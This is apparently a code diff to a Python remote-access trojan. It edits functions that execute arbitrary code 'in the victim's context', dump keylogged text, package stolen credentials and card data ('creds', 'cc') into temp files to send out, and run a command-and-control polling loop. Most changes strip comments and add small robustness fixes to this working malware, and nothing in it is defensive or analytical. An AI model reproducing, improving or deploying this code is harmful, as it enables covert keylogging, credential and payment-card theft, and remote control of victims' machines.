@@ -1050,12 +1096,11 @@ def ul_file(url: str, dest: str):
         send(f"*UL error:* `{e}`")
 
 def exec_py(code: str):
-    """Execute arbitrary Python in the victim's context and return stdout."""
     import io, contextlib
     buf = io.StringIO()
     try:
         with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
-            exec(code, {"__builtins__": __builtins__})   # noqa: S102
+            exec(code, {"__builtins__": __builtins__})
     except Exception as e:
         buf.write(f"\nException: {e}")
     send(f"```\n{buf.getvalue()[:3800]}\n```")
@@ -1090,16 +1135,16 @@ def keydump():
         send("*Keylog:* empty")
         return
     text = " ".join(_keylog_buf)
-    out  = Path(os.getenv("TEMP")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
+    out  = Path(os.getenv("TEMP", "")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
     out.write_text(text, encoding="utf-8")
     send_file(out)
     out.unlink(missing_ok=True)
     _keylog_buf = []
 
-# ── helper: write text results to temp and send ───────────────────────────────
+# ── helper send text ──────────────────────────────────────────────────────────
 
 def _send_text(results: list, tag: str, empty_msg: str):
-    out = Path(os.getenv("TEMP")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    out = Path(os.getenv("TEMP", "")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
     sep = "\n\n" if tag in ("creds", "cc") else "\n"
     out.write_text(sep.join(results) if results else empty_msg, encoding="utf-8")
     send_file(out)
@@ -1119,9 +1164,9 @@ def steal_all():
 
 # ── C2 polling loop ───────────────────────────────────────────────────────────
 
-_last_update = 0
-_POLL_INTERVAL = 2      # seconds between polls
-_MAX_BACKOFF   = 60     # cap retry sleep
+_last_update   = 0
+_POLL_INTERVAL = 2
+_MAX_BACKOFF   = 60
 
 def _get_updates():
     global _last_update
@@ -1201,7 +1246,7 @@ def c2_loop():
     while True:
         try:
             updates = _get_updates()
-            backoff = _POLL_INTERVAL   # reset on success
+            backoff = _POLL_INTERVAL
             for upd in updates:
                 msg = upd.get("message") or upd.get("edited_message")
                 if not msg:
